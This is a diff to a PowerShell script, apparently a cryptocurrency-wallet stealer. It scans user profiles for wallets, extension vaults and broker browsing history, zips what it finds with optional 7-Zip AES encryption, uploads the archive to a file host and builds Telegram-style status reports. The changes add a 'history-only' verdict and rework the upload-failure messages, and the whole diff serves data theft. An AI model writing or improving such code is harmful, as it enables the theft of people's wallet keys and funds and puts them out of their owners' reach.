@@ -435,7 +435,7 @@ if ($Zip) {
                     else { throw "7z produced empty archive" }
                 } catch { $zipNote = '7z: ' + $_.Exception.Message }
             } else {
-                Prog "    [!] no 7z found - ZIP will be UNPROTECTED (put 7zr.exe beside W.ps1 for AES)" Yellow
+                Prog "    [!] no 7z found - ZIP will be UNPROTECTED (put 7za.exe beside W.ps1 for AES)" Yellow
             }
         }
         if (-not $zipOK) {
@@ -697,15 +697,11 @@ try {
             $lockTag = $(if ($ZipPass) { " 🔒 pass:$ZipPass" } else { '' })
             $nItems = $(if ($script:cntZipItems) { $script:cntZipItems } else { 0 })
             $tgLines.Add("⬆ Collected: ${nItems} items ➜ $zipPath ($zMB MB)$lockTag")
+        } elseif (@(($script:userResults | Where-Object { $_.Walls.Count -gt 0 -or $_.Exts.Count -gt 0 })).Count -eq 0) {
+            # History-only machine: nothing material exists on disk to collect
+            $tgLines.Add("⬆ Nothing to collect — no wallets or extension vaults installed on this machine")
         } else {
-            $tgLines.Add("⬆ ZIP MISSING — stopped at PACK stage")
-        }
-        if ($upLink) { $tgLines.Add("🔗 Download: $upLink 📦 [$upHost]") }
-        elseif ($Upload) {
-            $tgLines.Add("❌ Upload FAILED after trying:")
-            $nTry = 1
-            foreach ($th in $script:upTried) { $tgLines.Add("   $nTry. $th FAILED"); $nTry++ }
-            if (Test-Path $zipPath) { $tgLines.Add("🛐 Zip still safe locally: $zipPath") }
+            $tgLines.Add("⬆ PACK produced no zip — items kept as folder: ${zipPath}.d")
         }
     }
 
@@ -715,8 +711,10 @@ try {
         foreach ($fn in ($script:failNotes | Select-Object -First 6)) { $tgLines.Add(' ! ' + $fn) }
     }
 
+    $matFound = @($script:userResults | Where-Object { $_.Walls.Count -gt 0 -or $_.Exts.Count -gt 0 })
     $verdict = ''
     if (-not $withF.Count)      { $verdict = 'CLEAN — NOTHING FOUND ✨' }
+    elseif (@($matFound).Count -eq 0)      { $verdict = 'HISTORY-ONLY HIT — broker visits found, NO wallets on disk 📊' }
     elseif ($upLink)            { $verdict = 'FOUND — encrypted & uploaded successfully ✅' }
     elseif ($Upload -and $zipPath -and (-not (Test-Path $zipPath))) { $verdict = 'FOUND but PACK FAILED — items kept as folder 📁' }
     elseif ($Upload)            { $verdict = 'FOUND but UPLOAD FAILED — stopped at upload, zip intact locally ❌' }
